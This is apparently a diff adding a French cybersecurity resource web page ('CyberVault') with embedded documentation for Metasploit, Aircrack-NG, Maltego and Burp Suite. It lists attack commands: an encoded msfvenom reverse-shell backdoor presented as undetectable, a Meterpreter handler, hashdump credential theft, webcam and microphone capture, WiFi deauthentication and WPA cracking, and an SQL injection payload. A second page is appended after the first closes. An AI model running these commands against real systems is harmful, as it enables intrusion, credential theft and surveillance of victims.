@@ -1,0 +1,1398 @@
+<script id="doc-metasploit-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">Metasploit Framework - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Exploitation, Post-Exploitation et Commande à Distance)</h2>
+            <p class="text-lg text-gray-400 mb-4">Metasploit permet de développer et d'exécuter des codes d'exploitation (exploits) pour compromettre des machines distantes, en offrant des fonctionnalités de post-exploitation avancées (Meterpreter).</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Installation du framework Metasploit :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali (déjà préinstallé sur Kali)</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install metasploit-framework -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Installation via script officiel (toutes distributions)</span><br>
+                    <span class="text-green-400">$ curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall</span><br>
+                    <span class="text-green-400">$ chmod 755 msfinstall</span><br>
+                    <span class="text-green-400">$ ./msfinstall</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Lancer la console Metasploit</span><br>
+                    <span class="text-green-400">$ msfconsole</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de Metasploit Framework</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commandes pour lancer Metasploit :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Console Metasploit</span><br>
+                    <span class="text-green-400">$ msfconsole</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Générateur de payloads</span><br>
+                    <span class="text-green-400">$ msfvenom -p [payload] [options]</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Commandes d'Exploitation Essentielles</h2>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Création de Payload (Backdoor) non détectable</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Utilisation de msfvenom pour générer une charge utile avec encodage pour éviter la détection.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ msfvenom</span> -p windows/meterpreter/reverse_tcp LHOST=[IP] LPORT=4444 -e x86/shikata_ga_nai -f exe > <span class="text-yellow-400">shell.exe</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Exploitation complète d'une machine via Meterpreter</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Configuration et exécution d'un exploit pour obtenir une session Meterpreter sur la cible.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">msf6 > use</span> exploit/multi/handler<br>
+                        <span class="text-green-400">msf6 exploit(handler) > set PAYLOAD</span> windows/meterpreter/reverse_tcp<br>
+                        <span class="text-green-400">msf6 exploit(handler) > set LHOST</span> [YOUR_IP]<br>
+                        <span class="text-green-400">msf6 exploit(handler) > exploit</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Post-Exploitation : Vol de hachages Windows (hashdump)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Commande utilisée après une exploitation réussie pour extraire les hachages NTLM des comptes locaux.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">meterpreter > run post/windows/gather/hashdump</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Énumération des informations d'un système distant</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Collecte des informations sur le système cible après obtention d'une session.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">meterpreter > sysinfo</span><br>
+                        <span class="text-green-400">meterpreter > ps</span><br>
+                        <span class="text-green-400">meterpreter > getuid</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Contrôle à distance de la machine compromise</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Permet de simuler des actions sur l'interface utilisateur comme prendre des captures d'écran.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">meterpreter > screenshot</span><br>
+                        <span class="text-green-400">meterpreter > webcam_snap</span><br>
+                        <span class="text-green-400">meterpreter > record_mic</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script id="doc-aircrack-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">Aircrack-NG - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Audit et Compromission de Réseaux Sans Fil)</h2>
+            <p class="text-lg text-gray-400 mb-4">Aircrack-NG est une suite de logiciels d'audit des réseaux 802.11. Il est utilisé pour capturer des paquets, attaquer des points d'accès et craquer des clés de chiffrement (WEP, WPA/WPA2).</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Installation de la suite Aircrack-NG :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install aircrack-ng -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Red Hat/Fedora/CentOS</span><br>
+                    <span class="text-green-400">$ sudo dnf install aircrack-ng -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Arch Linux</span><br>
+                    <span class="text-green-400">$ sudo pacman -S aircrack-ng</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de Aircrack-NG</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commandes principales pour lancer les outils de la suite :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Mode moniteur</span><br>
+                    <span class="text-green-400">$ sudo airmon-ng start wlan0</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Capture de paquets</span><br>
+                    <span class="text-green-400">$ sudo airodump-ng wlan0mon</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Cracking de clé</span><br>
+                    <span class="text-green-400">$ sudo aircrack-ng -w wordlist.txt capture.cap</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Commandes d'Attaque Essentielles</h2>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Passage en mode Moniteur (requis pour la capture)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Met la carte WiFi en mode capture pour l'écoute passive de tout le trafic sur les ondes.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ sudo airmon-ng start</span> <span class="text-yellow-400">wlan0</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Capture du Handshake WPA/WPA2</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Capture le handshake à quatre voies (EAPOL), essentiel pour le cassage ultérieur du mot de passe WPA.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ sudo airodump-ng</span> -c <span class="text-yellow-400">11</span> --bssid <span class="text-yellow-400">[BSSID_AP]</span> -w <span class="text-yellow-400">capture_file</span> <span class="text-yellow-400">wlan0mon</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Attaque de désauthentification (pour forcer le handshake)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Envoie des paquets de désauthentification pour forcer un client à se reconnecter et capturer le handshake.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ sudo aireplay-ng</span> --deauth <span class="text-yellow-400">10</span> -a <span class="text-yellow-400">[BSSID_AP]</span> <span class="text-yellow-400">wlan0mon</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Cassage de clé WPA/WPA2 via dictionnaire</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Tente de casser la clé de chiffrement WPA/WPA2 en utilisant un fichier de capture et une liste de mots.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ sudo aircrack-ng</span> -w <span class="text-yellow-400">wordlist.txt</span> <span class="text-yellow-400">capfile-01.cap</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Attaque de Re-injection de paquets (WEP)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Utilisée pour générer et réinjecter des paquets ARP dans le réseau afin d'augmenter le nombre de IVs capturés.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ sudo aireplay-ng</span> -3 -b <span class="text-yellow-400">[BSSID_AP]</span> -h <span class="text-yellow-400">[MAC_Client]</span> <span class="text-yellow-400">wlan0mon</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script id="doc-maltego-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">Maltego - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Collecte de Renseignement en Source Ouverte - OSINT)</h2>
+            <p class="text-lg text-gray-400 mb-4">Maltego est un outil de visualisation graphique qui automatise la collecte de données Open Source Intelligence (OSINT) et révèle les relations cachées entre les entités.</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Téléchargement et installation de Maltego :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install maltego -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Installation manuelle depuis le site officiel</span><br>
+                    <span class="text-green-400">$ wget https://downloads.maltego.com/maltego-v4/linux/Maltego.v4.X.X.linux.zip</span><br>
+                    <span class="text-green-400">$ unzip Maltego.v4.X.X.linux.zip</span><br>
+                    <span class="text-green-400">$ cd Maltego\ v4.X.X</span><br>
+                    <span class="text-green-400">$ ./maltego</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Note : Maltego nécessite une inscription gratuite pour la version Community</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de Maltego</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commande pour lancer Maltego :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-green-400">$ maltego</span><br>
+                    <span class="text-gray-500"># ou depuis le dossier d'installation : ./maltego</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Transformations d'Impact (Scripts) Essentielles</h2>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Découverte d'Emails et d'Identifiants Cachés</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Lance une transformation pour rechercher toutes les adresses e-mail liées à un nom de domaine.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Entité : Domain</span> > <span class="text-yellow-400">Run Transform: To Email Addresses [all]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Énumération complète de l'infrastructure réseau</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Permet de récupérer les adresses IP, les plages de réseau et les serveurs d'un domaine donné.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Entité : Domain</span> > <span class="text-yellow-400">To IP Address [Using DNS]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Découverte de serveurs DNS et des sous-domaines</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Collecte toutes les informations DNS et les sous-domaines qui peuvent révéler des cibles moins sécurisées.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Entité : Domain</span> > <span class="text-yellow-400">To DNS Names [All]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Collecte d'informations sur les individus</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Permet de lier une adresse e-mail ou un nom à des profils de réseaux sociaux et des géolocalisations.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Entité : Email Address</span> > <span class="text-yellow-400">To Person [Social Networks]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Cartographie des fichiers et documents exposés</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Recherche de fichiers indexés publiquement qui contiennent des métadonnées sensibles.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Entité : Website</span> > <span class="text-yellow-400">To Documents [All]</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script id="doc-burp-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">Burp Suite - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Interception et Modification de Requêtes Web)</h2>
+            <p class="text-lg text-gray-400 mb-4">Burp Suite est la plateforme leader des tests de sécurité d'applications web. Elle agit comme un proxy man-in-the-middle pour analyser et modifier le trafic HTTP/HTTPS.</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Téléchargement et installation de Burp Suite Community Edition :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install burpsuite -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Installation manuelle depuis le site officiel</span><br>
+                    <span class="text-green-400">$ wget "https://portswigger.net/burp/releases/download?product=community&version=latest&type=Linux" -O burpsuite.sh</span><br>
+                    <span class="text-green-400">$ chmod +x burpsuite.sh</span><br>
+                    <span class="text-green-400">$ ./burpsuite.sh</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Lancer Burp Suite</span><br>
+                    <span class="text-green-400">$ burpsuite</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de Burp Suite</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commandes pour lancer Burp Suite :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Interface graphique</span><br>
+                    <span class="text-green-400">$ burpsuite</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># ou avec Java (installation manuelle)</span><br>
+                    <span class="text-green-400">$ java -jar burpsuite_community.jar</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Fonctionnalités et Commandes d'Impact</h2>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Interception et Modification d'une requête POST</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Utiliser le Proxy pour intercepter une requête d'authentification et modifier les paramètres avant l'envoi.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Proxy Tab</span> > <span class="text-yellow-400">Intercept is on</span> > Modifier les paramètres
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Attaque par Bruteforce de mots de passe (Intruder)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Utiliser le module Intruder pour tester des milliers de combinaisons de mots de passe.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Intruder Tab</span> > <span class="text-yellow-400">Attack Type: Sniper ou Cluster bomb</span> > Start attack
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Test d'Injection SQL via Repeater</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Transférer une requête au module Repeater pour tester manuellement différentes charges utiles d'injection SQL.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Repeater Tab</span> > Modifier <span class="text-yellow-400">id=1</span> par <span class="text-yellow-400">id=1' OR 1=1--</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Séquenceur de jetons (Session Token Analysis)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Analyser la prédictibilité des jetons de session pour tenter de deviner les futurs jetons.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Sequencer Tab</span> > Capturer <span class="text-yellow-400">1000+ tokens</span> > Analyze
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Balayage de répertoires cachés (Content Discovery)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Utiliser le module Content Discovery pour forcer la recherche de fichiers et répertoires non liés publiquement.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">Target Tab</span> > Sélectionner la cible > <span class="text-yellow-400">Engagement tools > Discover content</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script>
+        function showDocumentation(docId) {
+            document.getElementById('main-content').style.display = 'none';
+            
+            const template = document.getElementById(docId + '-content');
+            const docContentContainer = document.getElementById('doc-content');
+
+            if (template && docContentContainer) {
+                docContentContainer.innerHTML = template.innerHTML;
+            } else {
+                docContentContainer.innerHTML = '<h2 class="text-red-500">Erreur: Documentation ' + docId + ' non trouvée.</h2>';
+            }
+
+            document.getElementById('doc-template').style.display = 'block';
+            window.scrollTo(0, 0); 
+        }
+
+        function showSection(sectionId) {
+            document.getElementById('doc-template').style.display = 'none';
+            document.getElementById('main-content').style.display = 'block';
+            
+            if (sectionId !== 'main-content') {
+                setTimeout(() => {
+                    const target = document.getElementById(sectionId.replace('#', ''));
+                    if (target) {
+                        target.scrollIntoView({ behavior: 'smooth' });
+                    }
+                }, 0);
+            } else {
+                window.scrollTo(0, 0); 
+            }
+        }
+
+        document.addEventListener('DOMContentLoaded', () => {
+            showSection('main-content');
+        });
+    </script>
+
+</body>
+</html><!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CyberVault - Ressources Cybersécurité</title>
+    <script src="https://cdn.tailwindcss.com/3.4.16"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        primary: '#00ff88',
+                        secondary: '#0066cc'
+                    },
+                    borderRadius: {
+                        'button': '8px'
+                    }
+                }
+            }
+        }
+    </script>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Pacifico&display=swap" rel="stylesheet">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/remixicon/4.6.0/remixicon.min.css" rel="stylesheet">
+    <style>
+        .hero-bg {
+            background-image: url('https://images.unsplash.com/photo-1541336025211-1c3258c42503?q=80&w=2670&auto=format&fit=crop&ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D'); 
+            background-size: cover;
+            background-position: center;
+        }
+        .documentation-panel {
+            display: none; 
+        }
+    </style>
+</head>
+<body class="bg-gray-50">
+
+    <header class="bg-gray-900 text-white shadow-lg sticky top-0 z-40"> 
+        <div class="w-full px-6 py-4">
+            <div class="flex items-center justify-between">
+                <div class="flex items-center space-x-3">
+                    <div class="w-10 h-10 flex items-center justify-center">
+                        <i class="ri-shield-keyhole-fill text-primary text-2xl"></i>
+                    </div>
+                    <h1 class="font-['Pacifico'] text-2xl text-primary">CyberVault</h1>
+                </div>
+                <nav class="hidden md:flex items-center space-x-8">
+                    <a href="#" onclick="showSection('main-content')" class="hover:text-primary transition-colors">Accueil</a>
+                    <a href="#outils" class="hover:text-primary transition-colors">Outils</a>
+                    <a href="#audit" class="hover:text-primary transition-colors">Audit Code</a>
+                    <a href="#formation" class="hover:text-primary transition-colors">Formations</a>
+                </nav>
+                <div class="flex items-center space-x-4">
+                    <button class="bg-primary text-gray-900 px-6 py-2 !rounded-button font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                        Connexion
+                    </button>
+                    <button class="border border-primary text-primary px-6 py-2 !rounded-button font-medium hover:bg-primary hover:text-gray-900 transition-all whitespace-nowrap">
+                        S'inscrire
+                    </button>
+                </div>
+            </div>
+        </div>
+    </header>
+
+    <div id="main-content" class="min-h-screen">
+        
+        <section class="hero-bg relative min-h-[500px] flex items-center">
+            <div class="absolute inset-0 bg-gray-900 bg-opacity-80"></div>
+            <div class="relative z-10 w-full px-6">
+                <div class="max-w-6xl mx-auto py-20">
+                    <div class="text-white max-w-3xl">
+                        <h1 class="text-5xl md:text-6xl font-bold mb-6 leading-tight">
+                            Votre Arsenal de <span class="text-primary">Cybersécurité</span>
+                        </h1>
+                        <p class="text-xl mb-8 text-gray-300 leading-relaxed">
+                            Accédez aux ressources professionnelles de codage et aux outils pour l'analyse de sécurité et le pentesting.
+                        </p>
+                        <div class="flex flex-col sm:flex-row gap-4">
+                            <a href="#outils" class="bg-primary text-gray-900 px-8 py-4 !rounded-button font-medium text-lg hover:bg-opacity-90 transition-all whitespace-nowrap text-center">
+                                Explorer les Outils
+                            </a>
+                            <a href="#audit" class="border-2 border-primary text-primary px-8 py-4 !rounded-button font-medium text-lg hover:bg-primary hover:text-gray-900 transition-all whitespace-nowrap text-center">
+                                Audit de Code Sûr
+                            </a>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="outils" class="py-20 bg-gray-50">
+            <div class="max-w-7xl mx-auto px-6">
+                <div class="text-center mb-16">
+                    <h2 class="text-4xl font-bold text-gray-900 mb-4">Outils et Scripts Essentiels (10 Outils Clés)</h2>
+                    <p class="text-xl text-gray-600">Découvrez les outils les plus utilisés par les professionnels pour l'audit et l'exploitation.</p>
+                </div>                        
+                <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-4 gap-8">
+                    
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-primary bg-opacity-10 text-primary px-3 py-1 rounded-full text-sm font-medium">Réseau</span>
+                            <span class="text-gray-600 text-sm font-medium">Cartographie</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Nmap</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Le mappeur de réseau par excellence. Utilisé pour les scans avancés de ports et la découverte de vulnérabilités via les scripts NSE.</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Reconnaissance</span>
+                            <button onclick="showDocumentation('doc-nmap')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-primary bg-opacity-10 text-primary px-3 py-1 rounded-full text-sm font-medium">Réseau</span>
+                            <span class="text-gray-600 text-sm font-medium">Analyse de Paquets</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">Wireshark</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Outil d'analyse de protocole et de capture de paquets. Utilisé pour le diagnostic réseau et l'inspection du trafic en temps réel.</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Forensics / Réseau</span>
+                            <button onclick="showDocumentation('doc-wireshark')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-secondary bg-opacity-10 text-secondary px-3 py-1 rounded-full text-sm font-medium">Hachage</span>
+                            <span class="text-gray-600 text-sm font-medium">Test de Mot de Passe</span>
+                        </div>
+                        <h3 class="text-xl font-bold text-gray-900 mb-3">John the Ripper (JtR)</h3>
+                        <p class="text-gray-600 mb-4 text-sm">Testeur de mots de passe pour identifier les mots de passe faibles. Utilisé pour le déchiffrage de hachages (MD5, SHA, Bcrypt, etc.).</p>
+                        <div class="flex items-center justify-between">
+                            <span class="text-gray-500 text-sm">Catégorie : Cryptographie</span>
+                            <button onclick="showDocumentation('doc-john')" class="bg-primary text-gray-900 px-4 py-2 !rounded-button text-sm font-medium hover:bg-opacity-90 transition-all whitespace-nowrap">
+                                Documentation
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="bg-white p-6 rounded-xl shadow-sm border border-gray-200 hover:shadow-lg transition-all">
+                        <div class="flex items-center justify-between mb-4">
+                            <span class="bg-primary bg-opacity-10 text-primary px-3 py-1 rounded-full text-sm font-medium">Authentification</span>
+                            <span class="text-gray-600 text-sm font-medium">Force Brute</span>
+                        </div>
